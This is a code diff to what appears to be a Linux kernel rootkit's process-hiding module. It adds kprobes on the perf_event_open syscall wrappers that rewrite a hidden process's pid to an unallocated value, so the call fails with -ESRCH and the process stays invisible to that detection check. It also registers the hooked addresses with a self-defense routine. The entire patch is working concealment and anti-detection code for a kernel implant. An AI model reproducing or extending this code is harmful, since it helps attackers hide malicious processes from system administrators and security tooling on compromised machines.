@@ -9,6 +9,7 @@
 #include "../ftrace/hook_helper.h"
 #include "../include/hidden_pids.h"
 #include "../include/pid_probes.h"
+#include "../include/selfdefense.h"
 
 #ifndef PRIO_PROCESS
 #define PRIO_PROCESS 0
@@ -660,6 +661,94 @@ static struct ftrace_hook hooks[] = {
     HOOK("__ia32_compat_sys_sysinfo",         hook_sysinfo_compat_ia32,     &orig_sysinfo_compat_ia32),
 };
 
+#if LINUX_VERSION_CODE < KERNEL_VERSION(5,16,0)
+/* 4.17..5.15: kernel/events/core.c is built without ftrace instrumentation,
+ * so the ftrace IPMODIFY row above cannot attach. A plain kprobe can still
+ * intercept the syscall wrapper; instead of skipping the original (which
+ * needs the INT3 skip-trampoline dance), rewrite the hidden pid argument to
+ * a guaranteed-unallocated pid. The real syscall then returns -ESRCH with
+ * the same errno as every other PID oracle, and no perf event is created. */
+static void notrace nch_perf_kp_post(struct kprobe *p, struct pt_regs *regs,
+                                     unsigned long flags)
+{
+    (void)p; (void)regs; (void)flags;
+}
+
+static int notrace nch_perf_kp_pre(struct kprobe *p, struct pt_regs *regs)
+{
+    struct pt_regs *inner = (struct pt_regs *)regs->di;
+
+    (void)p;
+    if (!inner)
+        return 0;
+    if (should_hide_probe((int)inner->si))
+        inner->si = 0x7fffffffUL;   /* > pid_max: find_vpid -> -ESRCH */
+    return 0;
+}
+
+static int notrace nch_perf_ia32_kp_pre(struct kprobe *p, struct pt_regs *regs)
+{
+    struct pt_regs *inner = (struct pt_regs *)regs->di;
+
+    (void)p;
+    if (!inner)
+        return 0;
+    if (should_hide_probe((int)inner->cx))
+        inner->cx = 0x7fffffffUL;
+    return 0;
+}
+
+static struct kprobe nch_perf_kp;
+static struct kprobe nch_perf_ia32_kp;
+static bool nch_perf_kp_on;
+static bool nch_perf_ia32_kp_on;
+
+static void nch_perf_kprobe_install_one(struct kprobe *kp, const char *sym,
+                                        kprobe_pre_handler_t pre)
+{
+    unsigned long addr = (unsigned long)resolve_sym(sym);
+
+    if (!addr) {
+        pr_err("nch: perf_event_open kprobe %s unresolved\n", sym);
+        return;
+    }
+    memset(kp, 0, sizeof(*kp));
+    kp->addr = (kprobe_opcode_t *)addr;
+    kp->pre_handler = pre;
+    kp->post_handler = nch_perf_kp_post;   /* suppress OPTPROBES */
+    sd_protect_addr_named(addr, sym);
+    if (register_kprobe(kp) == 0) {
+        if (kp == &nch_perf_kp)
+            nch_perf_kp_on = true;
+        else
+            nch_perf_ia32_kp_on = true;
+    } else {
+        pr_err("nch: perf_event_open kprobe %s registration failed\n", sym);
+    }
+}
+
+static void nch_perf_kprobes_install(void)
+{
+    nch_perf_kprobe_install_one(&nch_perf_kp, "__x64_sys_perf_event_open",
+                                nch_perf_kp_pre);
+    nch_perf_kprobe_install_one(&nch_perf_ia32_kp,
+                                "__ia32_sys_perf_event_open",
+                                nch_perf_ia32_kp_pre);
+}
+
+static void nch_perf_kprobes_remove(void)
+{
+    if (nch_perf_kp_on) {
+        unregister_kprobe(&nch_perf_kp);
+        nch_perf_kp_on = false;
+    }
+    if (nch_perf_ia32_kp_on) {
+        unregister_kprobe(&nch_perf_ia32_kp);
+        nch_perf_ia32_kp_on = false;
+    }
+}
+#endif /* 4.17 <= version < 5.16 */
+
 #else  /* <4.17: kprobe backend, INT3-safe direct-arg hooks */
 
 static notrace int hook_kill_kp(struct pt_regs *regs)
@@ -809,10 +898,20 @@ static struct ftrace_hook hooks[] = {
 
 notrace int pid_probes_init(void)
 {
-    return fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
+    int rc = fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
+
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0) && \
+    LINUX_VERSION_CODE < KERNEL_VERSION(5,16,0)
+    nch_perf_kprobes_install();
+#endif
+    return rc;
 }
 
 notrace void pid_probes_exit(void)
 {
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0) && \
+    LINUX_VERSION_CODE < KERNEL_VERSION(5,16,0)
+    nch_perf_kprobes_remove();
+#endif
     fh_remove_hooks(hooks, ARRAY_SIZE(hooks));
 }
